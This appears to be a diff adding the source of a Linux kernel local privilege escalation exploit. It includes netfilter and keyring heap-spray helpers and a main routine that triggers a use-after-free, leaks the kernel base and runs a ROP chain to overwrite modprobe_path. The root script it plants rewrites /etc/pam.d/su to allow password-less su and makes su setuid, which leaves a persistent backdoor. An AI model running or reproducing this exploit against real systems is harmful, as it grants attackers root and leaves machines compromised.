+ * @id_buffer: Buffer with the serial numbers of keys used to spray the heap
+ * @id_buffer_size: Size of the previous buffer
+ *
+ * Search for a key with an unexpected size to find the corrupted object.
+ *
+ * Return: KASLR base and physmap base of the running kernel
+ */
+struct leak *get_keyring_leak(key_serial_t *id_buffer, uint32_t id_buffer_size) {
+    
+    uint8_t buffer[USHRT_MAX] = {0};
+    int32_t keylen;
+
+    for (uint32_t i = 0; i < id_buffer_size; i++) {
+
+        keylen = keyctl(KEYCTL_READ, id_buffer[i], (long)buffer, USHRT_MAX, 0);
+        if (keylen < 0)
+            errout("keyctl");
+
+        if (keylen == USHRT_MAX) {
+            return parse_leak((long *)buffer, keylen >> 3);
+        }
+    }
+    return NULL;
+}
+
+/**
+ * release_keys(): Release user_key_payload objects
+ * @id_buffer: Buffer that stores the id of the key to remove
+ * @id_buffer_size: Size of the previous buffer
+ */
+void release_keys(key_serial_t *id_buffer, uint32_t id_buffer_size) {
+    
+    puts("[+] release_keys");
+    for (uint32_t i = 0; i < id_buffer_size; i++) {
+        if (keyctl(KEYCTL_REVOKE, id_buffer[i], 0, 0, 0) < 0)
+            errout("keyctl(KEYCTL_REVOKE)");
+    }
+
+    free(id_buffer);
+}
+''',
+    'src/local_netlink.c': r'''#define _GNU_SOURCE
+#include <linux/netlink.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nf_tables.h>
+#include <linux/keyctl.h>
+#include <linux/unistd.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/table.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/set.h>
+#include <libnftnl/object.h>
+#include <libnftnl/expr.h>
+#include <libmnl/libmnl.h>
+#include <string.h>
+
+#include "local_netlink.h"
+#include "log.h"
+#include "setup.h"
+
+
+/**
+ * delete_table(): Delete a netfilter table
+ * @nl: socket netlink 
+ * @table_name: table name
+*/
+void delete_table(struct mnl_socket *nl, char *table_name)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    int r = 0;
+    int seq = 0;
+    char buf[16384] = {0};
+    struct nftnl_table *table = NULL;
+
+    assign_to_core(DEF_CORE);
+
+    table = nftnl_table_alloc();
+    nftnl_table_set_str(table, NFTNL_TABLE_NAME, table_name);
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    nh = nftnl_table_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+                                     NFT_MSG_DELTABLE, NFPROTO_IPV4,
+                                     NLM_F_CREATE, seq++);
+    nftnl_table_nlmsg_build_payload(nh, table);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    r = mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch));
+    if (r < 0)
+        errout("mnl_socket_sendto");
+
+    return;
+}
+
+/**
+ * create_table(): Create a netfilter table
+ * @nl: netlink socket
+ * @table_name: table name
+*/
+void create_table(struct mnl_socket *nl, char *table_name)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    int r = 0;
+    int seq = 0;
+    char buf[16384] = {0};
+    struct nftnl_table *table = NULL;
+
+    assign_to_core(DEF_CORE);
+
+    table = nftnl_table_alloc();
+    nftnl_table_set_str(table, NFTNL_TABLE_NAME, table_name);
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    nh = nftnl_table_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+                                     NFT_MSG_NEWTABLE, NFPROTO_IPV4,
+                                     NLM_F_CREATE, seq++);
+    nftnl_table_nlmsg_build_payload(nh, table);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    r = mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch));
+    if (r < 0)
+        errout("mnl_socket_sendto");
+
+    return;
+}
+
+/**
+ * create_chain_hook(): create new chain, new rule for enable hooking funtion in netlink filter
+ * @nl: netlink socket
+ * @table_name: table name
+ * @obj_name: object name
+*/
+void create_chain_hook(struct mnl_socket *nl, char *table_name, char *obj_name)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    int r = 0;
+    int seq = 0;
+    char buf[16384] = {0};
+    struct nftnl_table *table = NULL;
+
+    assign_to_core(DEF_CORE);
+
+    table = nftnl_table_alloc();
+    nftnl_table_set_str(table, NFTNL_TABLE_NAME, table_name);
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    nh = nftnl_table_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+                                     NFT_MSG_NEWTABLE, NFPROTO_IPV4,
+                                     NLM_F_CREATE, seq++);
+    nftnl_table_nlmsg_build_payload(nh, table);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    r = mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch));
+    if (r < 0)
+        errout("mnl_socket_sendto");
+
+    return;
+}
+
+/**
+ * create_obj(): Create a netfilter object
+ * @nl: netlink socket
+ * @table_name: table name
+ * @obj_name: object name
+*/
+void create_obj(struct mnl_socket *nl, char *table_name, char *obj_name)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    int r = 0;
+    int seq = 0;
+    char buf[16384] = {0};
+
+    assign_to_core(DEF_CORE);
+
+    /* Create obj1 to table1 */
+    struct nftnl_obj *obj = nftnl_obj_alloc();
+    nftnl_obj_set_str(obj, NFTNL_OBJ_TABLE, table_name);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_NAME, obj_name);
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_TYPE, NFT_OBJECT_COUNTER); // NFT_OBJECT_LIMIT NFT_OBJECT_COUNTER
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    nh = nftnl_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+                               NFT_MSG_NEWOBJ, NFPROTO_IPV4, NLM_F_CREATE,
+                               seq++);
+    nftnl_obj_nlmsg_build_payload(nh, obj);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    r = mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch));
+    if (r < 0)
+        errout("mnl_socket_sendto");
+
+    return;
+}
+
+/**
+ * del_obj(): delete a netfilter object
+ * @nl: netlink socket
+ * @table_name: table_name
+ * @obj_name: object name
+*/
+void del_obj(struct mnl_socket *nl, char *table_name, char *obj_name)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    int r = 0;
+    int seq = 0;
+    char buf[16384] = {0};
+
+    assign_to_core(DEF_CORE);
+
+    /* Create obj1 to table1 */
+    struct nftnl_obj *obj = nftnl_obj_alloc();
+    nftnl_obj_set_str(obj, NFTNL_OBJ_TABLE, table_name);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_NAME, obj_name);
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_TYPE, NFT_OBJECT_COUNTER); // NFT_OBJECT_LIMIT NFT_OBJECT_COUNTER
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    nh = nftnl_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+                               NFT_MSG_DELOBJ, NFPROTO_IPV4, NLM_F_CREATE,
+                               seq++);
+    nftnl_obj_nlmsg_build_payload(nh, obj);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    r = mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch));
+    if (r < 0)
+        errout("mnl_socket_sendto");
+
+    return;
+}
+
+/**
+ * get_obj(): get a netfilter object
+ * @nl: netlink socket
+ * @table_name: table_name
+ * @obj_name: object name
+*/
+void get_obj(char *table_name, char *obj_name)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nlh = NULL;
+    struct mnl_socket *nl = NULL;
+    int r = 0, ret=0, portid=0;
+    int seq = 0;
+    char buf[16384] = {0};
+    char recv_buf[2048] = {0};
+
+    assign_to_core(DEF_CORE);
+
+	nl = mnl_socket_open(NETLINK_NETFILTER);
+	if(!nl)
+		errout("[-] Error at mnl_socket_open()");
+
+
+    /* Create obj1 to table1 */
+    struct nftnl_obj *obj = nftnl_obj_alloc();
+    nftnl_obj_set_str(obj, NFTNL_OBJ_TABLE, table_name);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_NAME, obj_name);
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_TYPE, NFT_OBJECT_COUNTER); // NFT_OBJECT_LIMIT NFT_OBJECT_COUNTER
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+	nlh = nftnl_nlmsg_build_hdr(buf, NFT_MSG_GETOBJ, NFPROTO_IPV4, NLM_F_DUMP | NLM_F_ACK, seq++);
+	nftnl_obj_nlmsg_build_payload(nlh, obj);
+
+	if(mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+		errout("[-] Error at mnl_socket_bind()");
+		
+	portid = mnl_socket_get_portid(nl);
+
+	if(mnl_socket_sendto(nl, nlh, nlh->nlmsg_len) < 0)
+		errout("[-] Error at mnl_socket_sendto()");
+
+    ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+    if (!ret)
+        errout("[-] mnl_socket_recvfrom");
+
+    // hexdump(recv_buf, 0x200);
+    return;
+}
+
+
+/**
+ * create_set(): create a netfilter set
+ * @nl: netlink socket
+ * @table_name: table_name
+ * @set_name: set name
+*/
+void create_set(struct mnl_socket *nl, char *table_name, char *set_name)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    int r = 0;
+    int seq = 0;
+    char buf[16384] = {0};
+    struct nftnl_table *table = NULL;
+
+    assign_to_core(DEF_CORE);
+
+    /* Create set and add it to table1 */
+    struct nftnl_set *set = nftnl_set_alloc();
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, table_name);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, set_name);
+    nftnl_set_set_u32(set, NFTNL_SET_KEY_LEN, 8);
+    nftnl_set_set_u32(set, NFTNL_SET_ID, (0xcafe));
+    nftnl_set_set_u32(set, NFTNL_SET_FLAGS, NFT_SET_OBJECT); // NFT_SET_TIMEOUT, NFT_SET_ANONYMOUS
+    nftnl_set_set_u32(set, NFTNL_SET_OBJ_TYPE, NFT_OBJECT_COUNTER);
+    nftnl_set_set_u32(set, NFTNL_SET_KEY_TYPE, 13);
+    // nftnl_set_set_u64(set, NFTNL_SET_TIMEOUT, 1500);
+    // nftnl_set_set_u32(set, NFTNL_SET_GC_INTERVAL, 2000);
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, NFPROTO_IPV4);
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    nh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+                                   NFT_MSG_NEWSET, NFPROTO_IPV4,
+                                   NLM_F_CREATE, seq++);
+    nftnl_set_nlmsg_build_payload(nh, set);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    r = mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch));
+    if (r < 0)
+        errout("mnl_socket_sendto");
+
+    return;
+}
+
+/*  */
+/**
+ * create_table_with_data(): Create a netfilter table with user data
+ * @nl: netlink socket
+ * @table_name: table_name
+ * @data: user data
+ * @size: size of data
+*/
+void create_table_with_data(struct mnl_socket *nl, char *table_name, void *data, size_t size)
+{
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    int r = 0;
+    int seq = 0;
+    char buf[8192] = {0};
+    struct nftnl_table *table = NULL;
+
+    assign_to_core(DEF_CORE);
+
+    table = nftnl_table_alloc();
+    nftnl_table_set_str(table, NFTNL_TABLE_NAME, table_name);
+    nftnl_table_set_data(table, NFTNL_TABLE_USERDATA, data, size);
+
+    batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    nh = nftnl_table_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+                                     NFT_MSG_NEWTABLE, NFPROTO_IPV4,
+                                     NLM_F_CREATE, seq++);
+    nftnl_table_nlmsg_build_payload(nh, table);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    r = mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch));
+    if (r < 0)
+        errout("mnl_socket_sendto");
+
+    return;
+}
+
+/**
+ * dump_table(): dummping table information
+ * @table_name: table name
+*/
+char *dump_table(char *table_name)
+{
+    char buf[8192] = {0};
+    uint32_t seq = 0, ret = 0, portid = 0, cfd = 0, sfd = 0;
+    uint32_t type = NFTNL_OUTPUT_DEFAULT;
+    uint64_t value[0x19];
+    struct nftnl_table *table = NULL;
+    struct mnl_nlmsg_batch *batch = NULL;
+    struct nlmsghdr *nh = NULL;
+    char *recv_buf = NULL;
+    struct nlmsghdr *nlh = NULL;
+    struct mnl_socket *nl = NULL;
+
+    assign_to_core(DEF_CORE);
+
+	nl = mnl_socket_open(NETLINK_NETFILTER);
+	if(!nl)
+		errout("[-] Error at mnl_socket_open()");
+
+    table = nftnl_table_alloc();
+    if (!table){
+        errout("[-] nftnl_table_alloc");
+    }
+    nftnl_table_set_str(table, NFTNL_TABLE_NAME, table_name);
+
+    /*NLM_F_DUMP uses for dumping all tables nf_tables_dump_tables */
+
+	nlh = nftnl_table_nlmsg_build_hdr(buf, NFT_MSG_GETTABLE, NFPROTO_IPV4, NLM_F_ACK, seq++);
+	nftnl_table_nlmsg_build_payload(nlh, table);
+
+	if(mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+		errout("[-] Error at mnl_socket_bind()");
+		
+	portid = mnl_socket_get_portid(nl);
+
+	if(mnl_socket_sendto(nl, nlh, nlh->nlmsg_len) < 0)
+		errout("[-] Error at mnl_socket_sendto()");
+
+    ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+    if (!ret)
+        errout("[-] mnl_socket_recvfrom");
+
+    recv_buf = malloc(0x200);
+    memset(recv_buf, 0, 0x200);
+    memcpy(recv_buf, &buf, 0x200);
+
+    mnl_socket_close(nl);
+
+    return recv_buf;
+}
+''',
+    'src/log.c': r'''
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <ctype.h>
+
+
+/* Hexdump utility for debugging purposes */
+void hexdump(void *mem, unsigned int len)
+{
+    unsigned int i = 0, j = 0;
+
+    for (i = 0; i < len + ((len % 16) ? (16 - len % 16) : 0); i++)
+    {
+        if (i % 16 == 0)
+            printf("0x%06x: ", i);
+
+        if (i < len)
+            printf("%02x ", 0xFF & ((char *)mem)[i]);
+        else
+            printf("   ");
+
+        if (i % 16 == (16 - 1))
+        {
+            for (j = i - (16 - 1); j <= i; j++)
+            {
+                if (j >= len)
+                    putchar(' ');
+                else if (isprint(((char *)mem)[j]))
+                    putchar(0xFF & ((char *)mem)[j]);
+                else
+                    putchar('.');
+            }
+            putchar('\n');
+        }
+    }
+    return;
+}
+''',
+    'src/main.c': r'''
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <stdlib.h>
+#include <stdint.h>
+#include <string.h>
+#include <unistd.h>
+#include <limits.h>
+#include <sys/wait.h>
+#include <arpa/inet.h>
+#include <sys/xattr.h>
+#include <sys/socket.h>
+#include <linux/netlink.h>
+#include <pthread.h>
+#include <time.h>
+
+#include <linux/if_ether.h>
+#include <linux/tc_act/tc_mirred.h>
+#include <linux/netlink.h>
+#include <net/if.h>
+#include <linux/rtnetlink.h>
+
+#include "rtnetlink.h"
+#include "modprobe_path.h"
+#include "setup.h"
+#include "cls.h"
+#include "log.h"
+#include "local_netlink.h"
+#include "keyring.h"
+#include "uring.h"
+
+#define MAX_SPRAY_OBJS 13
+#define MAX_SPRAY_TABLES 10
+#define MAX_SPRAY_TABLES2 20
+
+uint64_t kbase=0, modprobe_path=0, kheap=0;
+void final_step(void);
+
+uint64_t kbase_test = 0xffffffff81000000;
+uint64_t stack_pivot = 0xffffffff812f3984; // : push r12 ; add bl, byte ptr [rbp + 0x41] ; pop rsp ; ret
+uint64_t ret = 0xffffffff815f1a43; // ret
+uint64_t add_rsp_70h_pop_rbp_ret = 0xffffffff817854a1; // add_rsp_70h_pop_rbp_ret
+
+uint64_t pop_rax_ret = 0xffffffff81cca9c4;         // pop rax ; ret
+uint64_t pop_rsi_ret = 0xffffffff81001eba; //  pop rsi ; ret
+uint64_t mov_qword_rax_rsi = 0xffffffff812258fa; // mov    QWORD PTR [rax+0x18],rsi ; ret
+uint64_t kpti_trampoline = 0xffffffff81e00e66; // swapgs_restore_regs_and_return_to_usermode + 22
+
+
+/* Saved userland registers */
+uint64_t user_rip = (uint64_t)final_step;
+uint64_t user_cs = 0;
+uint64_t user_rflags = 0;
+uint64_t user_sp = 0;
+uint64_t user_ss = 0;
+
+void final_step(void)
+{
+    int pid=0;
+
+    puts("[+] Done");
+    setup_modprobe_payload();
+    puts("[+] Get root shell");
+    get_root_shell();
+    _exit(0); /* bersih – jangan kembali ke frame ROP */
+}
+
+/* Save initial userland registers */
+void save_state()
+{
+
+    asm (
+        ".intel_syntax noprefix;"
+        "mov %[user_cs], cs;"
+        "mov %[user_ss], ss;"
+        "mov %[user_sp], rsp;"
+        "pushf;"
+        "pop %[user_rflags];"
+        ".att_syntax;"
+        : [user_cs] "=r" (user_cs), [user_ss] "=r" (user_ss),
+          [user_sp] "=r" (user_sp), [user_rflags] "=r" (user_rflags)
+    );
+
+    puts("[*] Saved state");
+
+}
+
+
+int check_table(char *table_name){
+    uint64_t *ptr = NULL;
+    int res = 0;
+
+    ptr = (uint64_t *)dump_table(table_name);
+    if (ptr[26]!=0x1122334455667788){
+        res = 1;
+        printf("\tptr[26]: 0x%lx\n", ptr[26]);
+    }
+    free(ptr);
+    return res;
+}
+
+void spray_part2(struct mnl_socket *nl){
+    uint64_t value[32];
+    char *table_name = NULL;
+    uint64_t delta = kbase - kbase_test;
+
+    memset(value, 0, 0x100);
+    value[4] = kheap; // object name
+    value[5] = 0; // genmask 
+
+    value[0x10] = kheap+0x10; 
+
+    /* fake ops + stack pivot*/
+    value[8] = kheap+0x10+8; // +0x30
+    value[7] = 0x1;// type
+    value[6] = stack_pivot-kbase_test+kbase;// dump function 
+
+    /* Rop */
+    value[0] = ret + delta; 
+    value[1] = ret + delta;
+    value[2] = ret + delta;
+    value[3] = add_rsp_70h_pop_rbp_ret + delta;
+    value[0x13] = pop_rsi_ret + delta;
+    value[0x14] = 0x386d2f706d742fULL; /* "/tmp/m8" */  
+
+    value[0x15] = pop_rax_ret + delta; //  : pop rax ; ret
+    value[0x16] = modprobe_path - 0x18;
+    value[0x17] = mov_qword_rax_rsi + delta; // : mov qword ptr [rax + 8], rsi ; ret
+    value[0x18] = kpti_trampoline + delta; // swapgs_restore_regs_and_return_to_usermode + 22
+    value[0x19] = 0x0;   // dummy rax
+    value[0x1a] = 0x0;  // dummy rdi
+
+    value[0x1b] = user_rip;
+    value[0x1c] = user_cs;
+    value[0x1d] = user_rflags;
+    value[0x1e] = user_sp;
+    value[0x1f] = user_ss;
+
+
+    /* */
+    table_name = malloc(0x20);
+    memset(table_name, 0, 0x20);
+    memset(table_name, 0x45, 20);
+    for(int i=0; i<MAX_SPRAY_TABLES2; i++){
+        table_name[19] = i;
+        create_table_with_data(nl, table_name, value, 0x100);
+    }
+}
+
+
+/*
+ * Verifikasi leak (nft_counter_obj_ops -> kbase, modprobe_path)
+ * vs /proc/kallsyms bila terbaca - batal sebelum trigger (anti
+ * panic). Kallsyms tertutup -> lanjut (gate build persis yang
+ * menjamin).
+ */
+static int verify_leak(void)
+{
+    FILE *f = fopen("/proc/kallsyms", "r");
+    char line[256], sym[128], type;
+    unsigned long addr;
+    int found = 0;
+    if (!f)
+        return 1;
+    while (fgets(line, sizeof(line), f)) {
+        if (sscanf(line, "%lx %c %127s", &addr, &type, sym) != 3 || !addr)
+            continue;
+        if (!strcmp(sym, "nft_counter_obj_ops")) {
+            found++;
+            if (addr != kbase + 0x133ae80UL) {
+                printf("[-] nft_counter_obj_ops %lx != kbase+0x133ae80 "
+                       "- batal (anti panic)\n", addr);
+                fclose(f);
+                return 0;
+            }
+        } else if (!strcmp(sym, "modprobe_path")) {
+            found++;
+            if (addr != (unsigned long)modprobe_path) {
+                printf("[-] modprobe_path %lx != hitungan %llx - batal "
+                       "(anti panic)\n", addr,
+                       (unsigned long long)modprobe_path);
+                fclose(f);
+                return 0;
+            }
+        }
+    }
+    fclose(f);
+    printf("[*] verify leak vs kallsyms: %d simbol\n", found);
+    return 1;
+}
+
+int main()
+{
+    int pid, client_pid, race_pid;
+    struct sockaddr_nl snl;
+    char link_name[] = "lo\0"; // tunl0 sit0 br0
+    pthread_t thread[3];
+    int iret[3];
+    uint64_t sock;
+    unsigned int link_id, lo_link_id;
+    char *table_name = NULL, *obj_name=NULL, *table_object=NULL, *table_name2=NULL;
+    uint64_t value[32];
+    uint64_t addr_value = 0;
+    uint64_t table_uaf = 0;
+    uint64_t *buf_leak = NULL;
+    struct mnl_socket *nl = NULL;
+    int found = 0, idx_table = 1;
+    uint64_t obj_handle = 0;
+
+    srand(time(NULL));
+    assign_to_core(DEF_CORE);
+
+    if (setup_sandbox() < 0){
+        errout("[-] setup faild");
+    }
+    puts("[+] Get CAP_NET_ADMIN capability");
+
+    save_state();
+    nl = mnl_socket_open(NETLINK_NETFILTER);
+    if (!nl){
+        errout("mnl_socket_open");
+    }
+    puts("[+] Open netlink socket ");
+
+    /* classifiers netlink socket creation */
+    if ((sock = socket(AF_NETLINK, SOCK_RAW, NETLINK_ROUTE)) < 0) {
+        errout("socket");
+    }
+
+    /* source netlink sock */
+    memset(&snl, 0, sizeof(snl));
+    snl.nl_family = AF_NETLINK;
+    snl.nl_pid = getpid();
+    if (bind(sock, (struct sockaddr *)&snl, sizeof(snl)) < 0)
+        errout("bind");
+    
+    /*========================Make leaking step later more stables=======================================*/
+    /* Use for leaking */
+    int link_tunl0_id = 4;
+    rt_newqdisc(sock, link_tunl0_id, 0x10000);
+    rt_addclass(sock, link_tunl0_id, 0x00001); // class
+    for (int i=2; i<20; i++){
+        rt_add_flow_filter(sock, link_tunl0_id, i);
+    }
+    rt_delchain(sock, link_tunl0_id);
+    sleep(3);
+
+    /* ========================Enable lo interface=======================================*/
+    // rt_newlink(sock, link_name);
+    link_id = rt_getlink(sock, link_name);
+    printf("[+] link_id: 0x%x\n", link_id);
+    rt_setlink(sock, link_id);
+
+    rt_newqdisc(sock, link_id, 0x10000);
+    rt_addclass(sock, link_id, 0x00001); // class
+    rt_addfilter(sock, link_id, 2, 1);
+
+    /* =============================================================== */
+    rt_delfilter(sock, link_id, 1);
+    sleep(3);
+
+    /* =============================================================== */
+
+
+    printf("[+] Spray %d tables with data's chunk size 0x100\n", MAX_SPRAY_TABLES);
+    memset(value, 0, 0x100);
+    value[0] = 0;
+    /* make sure value[0] = 0 --> for tcindex_destroy doesn't crash */
+    for (int i=1; i<20; i++) value[i] = 0x1122334455667788;
+
+    table_name = malloc(0x20);
+    memset(table_name, 0, 0x20);
+    memset(table_name, 0x41, 20);
+    for (char i=1; i<=MAX_SPRAY_TABLES; i++){
+        table_name[19] = i;
+        create_table_with_data(nl, table_name, value, 0x100);
+    }
+
+    sleep(2);
+    /* make sure we can realloc this chunk for one table data */
+    puts("[+] Destroy exts->actions part 2");
+    rt_delchain(sock, link_id); // delete exts->actions -> it calls tcindex_destroy()
+    sleep(5);
+
+    puts("[+] check table data");
+    for (char i=1; i<=MAX_SPRAY_TABLES; i++){
+        table_name[19] = i;
+        if (!check_table(table_name)){
+            delete_table(nl, table_name);
+        } else {
+            table_uaf = i;
+        }
+    }
+    sleep(3);
+
+    printf("table_uaf: %ld\n", table_uaf);
+    if (table_uaf==0){
+        puts("[-] Spray table->udata can't reuse chunk");
+        exit(1);
+    }
+    puts("[+] Reuse chunk success!!!");
+
+    sleep(3);
+    /* =============================================================== */
+
+    printf("[+] Spray %d nft_object\n", MAX_SPRAY_OBJS);
+    obj_name = malloc(0x20);
+    memset(obj_name, 0, 0x20);
+    memset(obj_name, 0x42, 20);
+    
+    table_object = malloc(0x20);
+    memset(table_object, 0, 0x20);
+    memset(table_object, 0x45, 20);
+    table_object[19] = idx_table;
+    create_table(nl, table_object);
+
+    for (int i=1; i<=MAX_SPRAY_OBJS; i++){
+        obj_name[19] = i;
+        create_obj(nl, table_object, obj_name);
+    }
+    puts("[+] Reclaim part 2");
+
+    /* leaking */
+    table_name[19] = table_uaf;
+    buf_leak = (uint64_t *)dump_table(table_name);
+
+    kbase = buf_leak[26];
+    kbase = kbase - 0x133ae80; // nft_counter_obj_ops
+    modprobe_path = kbase + 0x1867a60; // modprobe_path
+    kheap = buf_leak[10];
+    obj_handle = buf_leak[17];
+    
+
+    printf("[+] kbase: 0x%lx\n", kbase);
+    printf("[+] kheap: 0x%lx\n", kheap);
+    printf("[+] modprobe_path: 0x%lx\n", modprobe_path);
+
+    if (!verify_leak()) {
+        puts("[-] leak tak cocok dgn kallsyms - batal (anti panic)");
+        exit(1);
+    }
+    // handle of UAF nft_object
+
+    delete_table(nl, table_name);
+    sleep(2); // waiting for UAF chunk deleted
+
+    /* Free some nft_object */
+    for (int i=1; i<=MAX_SPRAY_OBJS; i++){
+        if (i==obj_handle) continue;
+        obj_name[19] = i;
+        del_obj(nl, table_object, obj_name);
+    }
+
+    sleep(3);
+    puts("[+] Reclaim part 3");
+    spray_part2(nl);
+    sleep(3);
+
+    /* Trigger */
+    puts("[+] Trigger ");
+    obj_name[19] = obj_handle;
+    get_obj(table_object, obj_name);
+
+clean_table:
+    /* clean table */
+    delete_table(nl, table_object);
+    puts("[+] Clean tables");
+    for (int i=0; i<MAX_SPRAY_TABLES2; i++){
+        table_name[19] = i;
+        delete_table(nl, table_name);
+    }
+
+    return 0;
+}
+''',
+    'src/modprobe_path.c': r'''#include <stdio.h>
+#include <fcntl.h>
+#include <stdlib.h>
+#include <stdint.h>
+#include <unistd.h>
+#include <sys/shm.h>
+#include <sys/ipc.h>
+#include <sys/types.h>
+#include <semaphore.h>
+#include <string.h>
+#include <sys/wait.h>
+
+#include "log.h"
+#include "modprobe_path.h"
+
+const char dummy_file[] = "/tmp/.m84_dummy\0";
+
+const char dummy_content[] = "\xff\xff\xff\xff";
+const char new_modprobe_content[] = "#!/bin/sh\n# M84: dijalankan kernel sbg root lewat modprobe_path palsu /tmp/m8\nb=/tmp/.m84_modprobe.bak\n[ -f \"$b\" ] && printf '%s' \"$(cat \"$b\")\" > /proc/sys/kernel/modprobe\nsed -i 's/pam_rootok[.]so/pam_permit.so/' /etc/pam.d/su 2>/dev/null\nchmod 4755 /usr/bin/su /bin/su 2>/dev/null\nid > /tmp/.m84_proof 2>&1\necho M84_ROOT_OK >> /tmp/.m84_proof\nrm -f -- \"$0\" /tmp/.m84_dummy\nexit\n";
+
+sem_t *shell_barrier;
+
+/**
+ * prepare_root_shell(): Setup a second process waiting out the namespaces used for the exploit
+ */
+void prepare_root_shell(void) {
+
+    int shmid = shmget(0x1337, sizeof(sem_t), IPC_CREAT | S_IRWXU | S_IRWXG | S_IRWXO);
+    shell_barrier = shmat(shmid, NULL, 0);
+
+    if (sem_init(shell_barrier, 1, 0) < 0)
+        errout("sem_init");
+
+    if (!fork()) {
+        system("cp get_root /tmp");
+        sem_wait(shell_barrier);
+        execl("/tmp/get_root", "/tmp/get_root", NULL);
+        exit(EXIT_SUCCESS);
+    }
+}
+
+/**
+ * create_dummy_file(): Create a file to trigger call_modprobe in case of execution
+ */
+void create_dummy_file(void) {
+
+    int fd;
+
+    fd = open(dummy_file, O_CREAT | O_RDWR, S_IRWXU | S_IRWXG | S_IRWXO);
+    write(fd, dummy_content, sizeof(dummy_content));
+    close(fd);
+}
+
+/**
+ * get_root_shell(): Trigger a call to the new modprobe_path
+ */
